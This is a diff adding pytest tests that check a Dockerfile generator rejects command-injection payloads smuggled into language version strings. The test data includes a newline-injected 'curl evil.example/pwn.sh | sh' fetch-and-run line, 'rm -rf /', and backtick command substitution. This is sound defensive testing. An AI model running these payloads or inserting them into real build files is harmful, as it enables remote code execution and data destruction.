@@ -1,4 +1,6 @@
-from ci_repro.dockerfile import DetectedLanguage, detect_languages, generate_dockerfile
+import pytest
+
+from ci_repro.dockerfile import DetectedLanguage, UnsafeVersionError, detect_languages, generate_dockerfile
 from ci_repro.resolve_actions import PinnedAction
 from ci_repro.workflow import Job, Step
 
@@ -120,6 +122,38 @@ def test_detect_languages_multiple_in_one_job():
     assert {lang.name for lang in langs} == {"python", "node"}
     text = generate_dockerfile("ubuntu-latest", langs)
     assert "lang_python" in text and "lang_node" in text
+
+
+def test_generate_dockerfile_rejects_newline_injection():
+    evil = "3.12\nRUN curl evil.example/pwn.sh | sh\n#"
+    with pytest.raises(UnsafeVersionError):
+        generate_dockerfile("ubuntu-latest", [DetectedLanguage(name="python", version=evil)])
+
+
+def test_generate_dockerfile_rejects_trailing_newline():
+    # regression: re.match with a $-anchored pattern matches *before* a
+    # single trailing \n rather than requiring the match to consume it, so
+    # "3.12\n" passed the original (.match-based) validation despite still
+    # containing a raw newline. Must use fullmatch.
+    with pytest.raises(UnsafeVersionError):
+        generate_dockerfile("ubuntu-latest", [DetectedLanguage(name="python", version="3.12\n")])
+
+
+def test_generate_dockerfile_rejects_other_dangerous_characters():
+    for evil in ['3.12"', "3.12`whoami`", "3.12; rm -rf /", "3.12 && curl x"]:
+        with pytest.raises(UnsafeVersionError):
+            generate_dockerfile("ubuntu-latest", [DetectedLanguage(name="python", version=evil)])
+
+
+@pytest.mark.parametrize(
+    "version",
+    ["3.12", "1.75.0", "pypy-3.11", "lts/hydrogen", "8.0.30", "3.12.0-rc.1", "1.21.x"],
+)
+def test_generate_dockerfile_accepts_realistic_version_strings(version):
+    # must not raise -- these are all real version specifiers actual
+    # setup-* actions accept
+    text = generate_dockerfile("ubuntu-latest", [DetectedLanguage(name="python", version=version)])
+    assert version in text
 
 
 def test_detect_languages_deduplicates_repeated_setup_steps():
